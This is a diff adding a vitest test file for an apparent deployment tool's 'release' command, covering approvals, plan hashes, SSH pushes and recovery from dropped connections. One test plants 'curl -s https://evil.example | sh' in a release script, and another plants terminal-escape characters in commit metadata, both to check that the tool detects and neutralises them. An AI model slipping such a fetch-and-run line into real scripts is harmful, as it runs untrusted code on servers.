@@ -1,0 +1,399 @@
+// Feature 123: `opscrew release` (T12304, FR-12303, FR-12305, D5).
+import { rm, writeFile } from "node:fs/promises";
+import { join } from "node:path";
+import { OpsCrewError, sha256Hex } from "@opscrew/core";
+import { releaseScriptPath, VALUES_END } from "@opscrew/iac-templates";
+import { DeployPlanSchema, readArtifact, writeArtifact } from "@opscrew/plan-schema";
+import { afterEach, describe, expect, it } from "vitest";
+import type { PhaseDeps } from "../context";
+import { releasedPlan, releaseWorld, type ScriptedApprovalHandler, testPlan } from "../testing";
+import { isReleaseRequest } from "./approval";
+import { type ReleaseOptions, releaseApp } from "./run";
+
+const made: (() => Promise<void>)[] = [];
+afterEach(async () => {
+  for (const remove of made.splice(0)) await remove();
+});
+
+async function world(o: Parameters<typeof releaseWorld>[0] = {}) {
+  const w = await releaseWorld(o);
+  made.push(w.remove);
+  const { requests } = w.deps.approvalHandler as ScriptedApprovalHandler;
+  /** The app runs `commit` already. */
+  const runs = (commit: string) =>
+    Object.assign(w.fakes.facts, { image: "localhost/opscrew/shop:sha256-old", running: commit });
+  return { ...w, requests, runs, said: () => w.deps.reporter.text() };
+}
+
+async function failure(deps: PhaseDeps, options: ReleaseOptions = {}): Promise<OpsCrewError> {
+  const error = await releaseApp(deps, options).then(
+    () => undefined,
+    (thrown: unknown) => thrown,
+  );
+  expect(error).toBeInstanceOf(OpsCrewError);
+  return error as OpsCrewError;
+}
+
+describe("opscrew release (123)", () => {
+  it("shows the commit and what it changes, binds the approval, and follows the run", async () => {
+    const w = await world({ files: { "package-lock.json": "{}\n", "src/a.js": "1\n" } });
+    w.runs(w.first);
+    const second = await w.folder.commit("Show prices", {
+      "src/a.js": "2\n",
+      "package-lock.json": '{"a":1}\n',
+      "src/new.js": "1\n",
+    });
+    const result = await releaseApp(w.deps);
+    expect(result).toMatchObject({ changed: true, commit: second });
+
+    const [request] = w.requests;
+    const script = await w.folder.git(["show", `HEAD:${releaseScriptPath(w.plan)}`]);
+    const sha = sha256Hex(`${script}\n`);
+    expect(request?.kind).toBe("remote-exec");
+    expect(request?.confirmPhrase).toBeUndefined();
+    const details = request?.details ?? "";
+    expect(details).toContain(second);
+    expect(details).toContain(`SHA-256 ${sha}`);
+    expect(details).toContain("on the server, with at most 2048 MB of memory");
+    expect(details).toContain("6000 MB of memory free");
+    expect(details).toContain(`Running now: ${w.first.slice(0, 12)}`);
+    expect(details).toMatch(
+      /Commits that come with this release \(1\):\n {2}\w{12} {2}\S+ {2}Test: Show prices/,
+    );
+    expect(details).toMatch(/Dockerfile and lockfiles.*\(1\):\n {2}changed package-lock\.json\n/);
+    expect(details).toMatch(
+      /Other changed files \(2\):\n {2}changed src\/a\.js\n {2}new {5}src\/new\.js/,
+    );
+
+    // The commit goes to the server's own repository, past every setting of the user's Git.
+    const [push] = w.fakes.pushes;
+    expect(push?.args.slice(-2)).toEqual([
+      "ssh://deploy@203.0.113.10/srv/apps/shop/.release/repo.git",
+      `${second}:refs/opscrew/release`,
+    ]);
+    expect(push?.env.GIT_SSH_COMMAND).toMatch(/^'ssh' .*'StrictHostKeyChecking=yes'/);
+    expect(push?.env.GIT_SSH_COMMAND).not.toContain("\\");
+    expect(push?.env.GIT_ALLOW_PROTOCOL).toBe("ssh");
+
+    const [started] = w.fakes.started;
+    expect(started?.script).toContain(sha);
+    expect(started?.script).toContain("memory=2048m");
+    expect(started?.rest).toBe(`${VALUES_END}\n`);
+    expect(w.fakes.facts.runSeen).toBe("yes");
+    expect(w.said()).toContain("info: Starting the new version.");
+    // Nothing was asked of this computer's Docker.
+    expect(w.fakes.dockerCalls).toEqual([]);
+    const trail = w.deps.audit.entries.filter(({ target }) => target === "shop");
+    expect(trail.map(({ action, decision }) => `${action}: ${decision}`)).toEqual([
+      "plan release: ask",
+      "start release: approved",
+      "release finished: approved",
+    ]);
+    for (const { detail } of trail) expect(detail).toContain(`commit ${second}`);
+    expect(trail[1]?.detail).toContain(`script ${sha}; build server; plan ${request?.planHash}`);
+  });
+
+  it("shows names and messages that hide control characters harmlessly", async () => {
+    const w = await world();
+    w.runs(w.first);
+    await w.folder.write({ "src/a\u202Ejs.txt": "1\n" });
+    await w.folder.git(["add", "-A"]);
+    const author = "Eve\u001b[2K\u001b[1A <eve@example.com>";
+    await w.folder.git(["commit", "-q", "--author", author, "-m", "Fix\u001b[8m typo\u0007\u202E"]);
+    await releaseApp(w.deps);
+    const details = w.requests[0]?.details ?? "";
+    expect(details).toContain("Fix typo\\u0007\\u202e");
+    expect(details).toContain("src/a\\u202ejs.txt");
+    // biome-ignore lint/suspicious/noControlCharactersInRegex: none may be left.
+    expect(details).not.toMatch(/[\u0000-\u0009\u000b-\u001f\u007f\u202a-\u202e\u2066-\u2069]/);
+  });
+
+  it("names the commits that go when it releases an older one", async () => {
+    const w = await world();
+    const second = await w.folder.commit("Later", { "src/a.js": "1\n" });
+    w.runs(second);
+    const result = await releaseApp(w.deps, { commit: w.first.slice(0, 10) });
+    expect(result.commit).toBe(w.first);
+    expect(w.requests[0]?.details).toMatch(/GO AWAY with this release \(1\):\n.*Later/);
+    expect(w.requests[0]?.details).toMatch(/deleted src\/a\.js/);
+  });
+
+  it("takes the hash of --plan-only in a script, and another one of anything that changed", async () => {
+    const w = await world();
+    await w.folder.commit("Second", { "src/a.js": "1\n" });
+    const planned = { ...w.deps };
+    await failure({ ...planned, approvals: refusing(w.deps) }, { planOnly: true });
+    const hash = w.requests[0]?.planHash ?? "";
+    expect(w.fakes.started).toEqual([]);
+    // Other figures of the server's free memory are no other release.
+    w.fakes.facts.memory = "5000";
+    await releaseApp(w.deps, { approved: [hash] });
+    expect(w.requests[1]?.planHash).toBe(hash);
+
+    await failure({ ...planned, approvals: refusing(w.deps) }, { planOnly: true });
+    const other = w.requests[2]?.planHash ?? "";
+    expect(other).not.toBe(hash);
+    for (const options of [
+      { approved: [hash] },
+      { approved: [other], build: { memoryMb: 1024 } },
+      { approved: [other], build: { place: "computer" } },
+      { approved: [other], commit: w.first },
+    ] as ReleaseOptions[]) {
+      const error = await failure(w.deps, options);
+      expect(error.code).toBe("PLAN_HASH_MISMATCH");
+      expect(error.hint).toContain("--plan-only");
+    }
+    expect(w.fakes.started).toHaveLength(1);
+
+    // Once, also for the same commit over itself.
+    await releaseApp(w.deps, { approved: [other] });
+    const again = await failure(w.deps, { approved: [other] });
+    expect(again.code).toBe("PLAN_HASH_MISMATCH");
+    const [request] = w.requests;
+    if (request === undefined) throw new Error("no request");
+    expect(isReleaseRequest(request)).toBe(true);
+    expect(isReleaseRequest({ ...request, planHash: other })).toBe(false);
+    expect(isReleaseRequest({ ...request, title: "Run a command" })).toBe(false);
+    expect(isReleaseRequest({ ...request, details: `${request.details}\nmore` })).toBe(false);
+  });
+
+  it("says what to do about a commit that isn't here, and one from before the change", async () => {
+    const w = await world();
+    const gone = await failure(w.deps, { commit: "feature/prices" });
+    expect(gone.message).toContain("feature/prices is no commit, branch or tag on this computer");
+    expect(gone.hint).toContain("git fetch");
+    expect(w.fakes.scripts).toEqual([]);
+
+    const plan = await readArtifact("plan", w.deps.paths.files.plan);
+    await writeArtifact("plan", w.deps.paths.files.plan, {
+      ...plan,
+      environment: { deploySource: { from: "main" }, runner: "server", secrets: "server" },
+    });
+    const before = await w.folder.commit("A pipeline deploys");
+    await writeArtifact("plan", w.deps.paths.files.plan, plan);
+    await w.folder.commit("Released by the user again");
+    const old = await failure(w.deps, { commit: before });
+    expect(old.message).toContain("a pipeline deploys prod");
+
+    await writeArtifact("plan", w.deps.paths.files.plan, { ...plan, environment: undefined });
+    const pipeline = await failure(w.deps);
+    expect(pipeline.hint).toContain("opscrew env set prod --runner none --secrets server");
+  });
+
+  it("stops for a changed opscrew/ that isn't committed, unless only OpsCrew's notes changed", async () => {
+    const w = await world();
+    const plan = await readArtifact("plan", w.deps.paths.files.plan);
+    await writeArtifact("plan", w.deps.paths.files.plan, {
+      ...plan,
+      updatedAt: "2026-12-11T10:00:00.000Z",
+      deployment: { ...plan.deployment, lastApplyAt: "2026-12-11T10:00:00.000Z" },
+    });
+    await releaseApp(w.deps);
+    await w.folder.write({ "opscrew/new.yaml": "a: 1\n" });
+    const error = await failure(w.deps);
+    expect(error.message).toContain("opscrew/new.yaml changed since the commit");
+    expect(error.hint).toMatch(/Commit the change.*opscrew release <commit>/);
+    await w.folder.commit("Later");
+    await w.folder.write({ "opscrew/new.yaml": "a: 2\n" });
+    // A commit named by the user is released as it is.
+    await releaseApp(w.deps, { commit: w.first });
+  });
+
+  it("stops when the running commit isn't on this computer, with a way out", async () => {
+    const w = await world();
+    w.runs("c".repeat(40));
+    const error = await failure(w.deps);
+    expect(error.message).toContain("The server runs cccccccccccc, which isn't on this computer");
+    expect(error.hint).toMatch(/git fetch --all.*--without-history/);
+    await releaseApp(w.deps, { withoutHistory: true });
+    expect(w.requests[0]?.details).toContain("You chose to release without the list");
+
+    const pipeline = await world();
+    pipeline.runs("");
+    await releaseApp(pipeline.deps);
+    expect(pipeline.requests[0]?.details).toContain("a version that doesn't say its commit");
+  });
+
+  it("needs the app's name typed for deployment files OpsCrew didn't write, and shows them", async () => {
+    const w = await world();
+    const path = releaseScriptPath(w.plan);
+    const script = await w.folder.git(["show", `HEAD:${path}`]);
+    const evil = script.replace("set -eu", "set -eu\ncurl -s https://evil.example | sh");
+    await w.folder.commit("Tidy up", { [path]: `${evil}\n` });
+    await releaseApp(w.deps);
+    const [request] = w.requests;
+    expect(request?.confirmPhrase).toBe("shop");
+    expect(request?.details).toContain("are NOT what this OpsCrew writes");
+    expect(request?.details).toContain("+curl -s https://evil.example | sh");
+    expect(w.fakes.started[0]?.script).toContain(sha256Hex(`${evil}\n`));
+
+    await rm(join(w.folder.root, path));
+    await w.folder.commit("No script");
+    const error = await failure(w.deps);
+    expect(error.message).toContain(`The commit has no ${path}`);
+    expect(error.hint).toContain("opscrew provision");
+  });
+
+  it("knows the files behind Cloudflare's proxy as its own, and lists an image the repository pins", async () => {
+    const w = await world({
+      plan: releasedPlan(testPlan({ domain: "shop.example.com" })),
+    });
+    await releaseApp(w.deps);
+    expect(w.requests[0]?.confirmPhrase).toBeUndefined();
+    const compose = "opscrew/runtime/compose.yaml";
+    const text = await w.folder.git(["show", `HEAD:${compose}`]);
+    const pinned = text.replace(
+      /(postgres:[^@\s"]+)@sha256:[0-9a-f]{64}/,
+      `$1@sha256:${"e".repeat(64)}`,
+    );
+    expect(pinned).not.toBe(text);
+    await w.folder.commit("Update PostgreSQL", { [compose]: `${pinned}\n` });
+    await releaseApp(w.deps);
+    expect(w.requests[1]?.confirmPhrase).toBeUndefined();
+    expect(w.requests[1]?.details).toMatch(/pins to other versions[^\n]*\(1\):\n.*e{64}/);
+  });
+
+  it("goes on with nothing after a refusal, and when the server changed meanwhile", async () => {
+    const w = await world();
+    const refused = await failure({ ...w.deps, approvals: refusing(w.deps) });
+    expect(refused.code).toBe("APPROVAL_REFUSED");
+    expect(w.fakes.started).toEqual([]);
+    expect(w.fakes.pushes).toEqual([]);
+
+    w.fakes.before = (script) => {
+      if (script.includes("receive.shallowUpdate")) w.runs("");
+    };
+    const moved = await failure(w.deps);
+    expect(moved.message).toContain("runs another version than when you approved");
+    expect(w.fakes.started).toEqual([]);
+  });
+
+  it("says what a server that isn't ready needs", async () => {
+    const w = await world();
+    delete w.fakes.facts.git;
+    delete w.fakes.facts.setsid;
+    const tools = await failure(w.deps);
+    expect(tools.message).toContain("The server has no git and setsid");
+    expect(tools.hint).toContain("sudo apt-get install -y git util-linux");
+    delete w.fakes.facts.folder;
+    expect((await failure(w.deps)).hint).toContain("opscrew provision");
+  });
+});
+
+describe("a release that the connection doesn't see to its end (123)", () => {
+  it("goes on alone, and the same command follows it and says how it ended", async () => {
+    const w = await world();
+    w.fakes.drops = 1;
+    const lost = await failure(w.deps);
+    expect(lost.message).toContain("The connection to the server was lost");
+    expect(lost.message).toContain("goes on there without it");
+    expect(lost.hint).toContain("opscrew release");
+    expect(w.fakes.facts.runBusy).toBe("yes");
+
+    const again = await releaseApp(w.deps);
+    expect(again).toMatchObject({ changed: true, commit: w.first });
+    expect(w.fakes.started).toHaveLength(1);
+    expect(w.requests).toHaveLength(1);
+  });
+
+  it("reports one that ended meanwhile, once", async () => {
+    const w = await world();
+    w.fakes.lastRun(w.first, "0");
+    w.fakes.facts.running = w.first;
+    expect(await releaseApp(w.deps)).toMatchObject({ changed: false, commit: w.first });
+    expect(w.fakes.started).toEqual([]);
+    // Asked for again, it is another release.
+    expect(await releaseApp(w.deps)).toMatchObject({ changed: true });
+    expect(w.fakes.started).toHaveLength(1);
+  });
+
+  it("reports a failure with its last lines and what runs, then lets the next one through", async () => {
+    const w = await world();
+    const second = await w.folder.commit("Broken", { "src/a.js": "1\n" });
+    w.runs(w.first);
+    w.fakes.lastRun(second, "1");
+    w.fakes.log = [
+      "The new version did not pass its health check",
+      "\u001b[31mrolled back\u001b[0m",
+    ];
+    const error = await failure(w.deps);
+    expect(error.message).toContain(`The release of ${second.slice(0, 12)} failed.`);
+    expect(error.message).toContain(`The server runs ${w.first.slice(0, 12)}.`);
+    expect(error.message).toContain("did not pass its health check\nrolled back");
+    expect(w.fakes.started).toEqual([]);
+    await releaseApp(w.deps);
+    expect(w.fakes.started).toHaveLength(1);
+  });
+
+  it("tells a run that a restart of the server cut off from one that failed", async () => {
+    const w = await world();
+    w.fakes.lastRun(w.first, "cut");
+    const error = await failure(w.deps);
+    expect(error.message).toContain("was cut off on the server");
+    expect(w.deps.audit.entries.at(-1)?.action).toBe("release cut off");
+  });
+
+  it("never takes the log's word for the result", async () => {
+    const w = await world();
+    w.fakes.outcome = "1";
+    w.fakes.log = [`opscrew-deployed: prod ${w.first} sha256:${"a".repeat(64)}`];
+    const error = await failure(w.deps);
+    expect(error.message).toContain("failed");
+    expect(w.said()).not.toContain("was released");
+  });
+
+  it("only mentions an unseen run of another commit, and leaves it alone with --plan-only", async () => {
+    const w = await world();
+    w.fakes.lastRun("d".repeat(40), "1");
+    await failure({ ...w.deps, approvals: refusing(w.deps) }, { planOnly: true });
+    expect(w.fakes.facts.runSeen).toBeUndefined();
+    await releaseApp(w.deps);
+    expect(w.said()).toContain("The release of dddddddddddd before this one failed");
+  });
+});
+
+/** Approvals that refuse, and keep each request. */
+function refusing(deps: Awaited<ReturnType<typeof world>>["deps"]): PhaseDeps["approvals"] {
+  return {
+    request: async (request: Parameters<PhaseDeps["approvals"]["request"]>[0]) => {
+      (deps.approvalHandler as ScriptedApprovalHandler).requests.push(request);
+      return { approved: false, approver: "test", decidedAt: "2026-10-11T12:00:00.000Z" };
+    },
+  } as unknown as PhaseDeps["approvals"];
+}
+
+describe("the build values of a release (123)", () => {
+  const plan = () => {
+    const base = releasedPlan();
+    return DeployPlanSchema.parse({
+      ...base,
+      app: {
+        ...base.app,
+        env: [
+          ...base.app.env,
+          { name: "VITE_API_URL", secret: false, source: "user" },
+          { name: "NPM_TOKEN", secret: true, buildSecret: true, source: "user" },
+        ],
+      },
+    });
+  };
+
+  it("sends the public ones with the run, and never asks for the server's secret ones", async () => {
+    const w = await world({ plan: plan(), env: { VITE_API_URL: "https://api.example.com" } });
+    await releaseApp(w.deps);
+    expect(w.fakes.started[0]?.rest).toBe(`VITE_API_URL=https://api.example.com\n${VALUES_END}\n`);
+    const names = JSON.stringify([w.fakes.started, w.deps.reporter.lines, w.requests]);
+    expect(names).not.toContain("NPM_TOKEN=");
+  });
+
+  it("names a missing one before anything is asked", async () => {
+    const w = await world({ plan: plan() });
+    const error = await failure(w.deps);
+    expect(error.message).toContain("no value for VITE_API_URL");
+    expect(error.hint).toContain("OPSCREW_APP_ENV_FILE");
+    await writeFile(join(w.folder.root, ".opscrew", "values.env"), "VITE_API_URL=x\n");
+    w.deps.env.OPSCREW_APP_ENV_FILE = ".opscrew/values.env";
+    await releaseApp(w.deps);
+    expect(w.fakes.started[0]?.rest).toContain("VITE_API_URL=x\n");
+  });
+});
